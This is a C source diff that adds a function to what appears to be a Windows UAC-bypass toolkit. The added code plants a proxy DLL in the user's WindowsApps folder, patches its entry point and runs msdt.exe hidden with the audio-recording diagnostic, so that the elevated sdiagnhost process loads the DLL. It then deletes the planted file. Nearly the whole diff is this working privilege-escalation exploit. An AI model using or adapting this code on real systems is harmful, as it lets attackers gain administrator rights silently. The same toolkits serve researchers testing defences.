@@ -1235,6 +1235,149 @@ NTSTATUS ucmMsdtMethod(
     return MethodResult;
 }
 
+#define MSDTAUDIO_RUN_COUNT        1
+#define MSDTAUDIO_TIMEOUT          90000
+#define MSDTAUDIO_WAIT_COMPLETION  1
+
+/*
+* ucmMsdtAudioMethod
+*
+* Purpose:
+*
+* Bypass UAC by dll hijack of sdiagnhost, audio diagnostics variant.
+* Uses AudioRecordingDiagnostic.xml instead of BluetoothDiagnostic.xml,
+* proxy dll AudioDiagnosticUtil.dll.
+*
+* https://github.com/MemDecompression/msdt-new-uac
+*
+*/
+NTSTATUS ucmMsdtAudioMethod(
+    _In_ PVOID ProxyDll,
+    _In_ DWORD ProxyDllSize
+)
+{
+    BOOLEAN bCleanupNeeded = FALSE;
+    UINT i;
+    DWORD dwWait;
+    NTSTATUS MethodResult = STATUS_ACCESS_DENIED;
+#ifndef _WIN64
+    NTSTATUS ntStatus = STATUS_ACCESS_DENIED;
+#endif
+    HANDLE hWizard = NULL;
+    HANDLE hWaitObjects[2];
+    WCHAR szPath[MAX_PATH * 2];
+    WCHAR szApp[MAX_PATH + 1];
+    WCHAR szParams[MAX_PATH * 2];
+
+#ifndef _WIN64
+    if (g_ctx->IsWow64) {
+        ntStatus = supEnableDisableWow64Redirection(TRUE);
+        if (!NT_SUCCESS(ntStatus))
+            return ntStatus;
+
+    }
+#endif
+
+    do {
+
+        RtlSecureZeroMemory(&szPath, sizeof(szPath));
+        if (!SHGetSpecialFolderPath(NULL, (LPWSTR)&szPath, CSIDL_LOCAL_APPDATA, FALSE))
+            break;
+
+        supConcatenatePaths(szPath, TEXT("Microsoft\\WindowsApps"), MAX_PATH);
+        supConcatenatePaths(szPath, AUDIODEDIAGNOSTICUTIL_DLL, MAX_PATH);
+
+        //
+        // Replace default Fubuki dll entry point with new.
+        //
+        if (!supReplaceDllEntryPoint(ProxyDll,
+            ProxyDllSize,
+            FUBIKI_ENTRYPOINT_MSDT,
+            FALSE))
+        {
+            break;
+        }
+
+        if (!supWriteBufferToFile(szPath, ProxyDll, ProxyDllSize))
+            break;
+
+        bCleanupNeeded = TRUE;
+
+        _strcpy(szApp, g_ctx->szSystemRoot);
+        supConcatenatePaths(szApp, SYSWOW64_DIR, MAX_PATH);
+        supConcatenatePaths(szApp, MSDT_EXE, MAX_PATH);
+
+        _strcpy(szParams, TEXT("-path "));
+        _strcat(szParams, g_ctx->szSystemRoot);
+        _strcat(szParams, TEXT("diagnostics\\index\\AudioRecordingDiagnostic.xml -skip yes"));
+
+        hWaitObjects[1] = g_ctx->SharedContext.hCompletionEvent;
+
+        i = MSDTAUDIO_RUN_COUNT;
+
+        do {
+
+            if (hWaitObjects[1])
+                ResetEvent(hWaitObjects[1]);
+
+            hWizard = supRunProcess3(szApp,
+                szParams,
+                NULL,
+                SW_HIDE);
+
+            if (hWizard == NULL)
+                break;
+
+#if (MSDTAUDIO_WAIT_COMPLETION != 0) 
+            if (hWaitObjects[1]) {
+                hWaitObjects[0] = hWizard;
+                dwWait = WaitForMultipleObjects(2, hWaitObjects, FALSE, MSDTAUDIO_TIMEOUT);
+            }
+            else {
+                dwWait = WaitForSingleObject(hWizard, MSDTAUDIO_TIMEOUT);
+            }
+#else //tests only
+            dwWait = WaitForSingleObject(hWizard, MSDTAUDIO_TIMEOUT);
+#endif
+
+            //
+            // Close the wizard window if it is still running.
+            //
+            if (dwWait != WAIT_OBJECT_0)
+                TerminateProcess(hWizard, WAIT_TIMEOUT);
+
+            CloseHandle(hWizard);
+            hWizard = NULL;
+
+            i--;
+        } while (i);
+
+
+    } while (FALSE);
+
+
+    if (bCleanupNeeded) {
+
+        i = 5;
+        do {
+            if (DeleteFile(szPath))
+                break;
+
+            Sleep(1000);
+            i--;
+        } while (i);
+    }
+
+#ifndef _WIN64
+    if (g_ctx->IsWow64) {
+        supEnableDisableWow64Redirection(FALSE);
+    }
+#endif
+
+    supSetGlobalCompletionEvent();
+    return MethodResult;
+}
+
 /*
 * ucmDotNetSerialMethod
 *
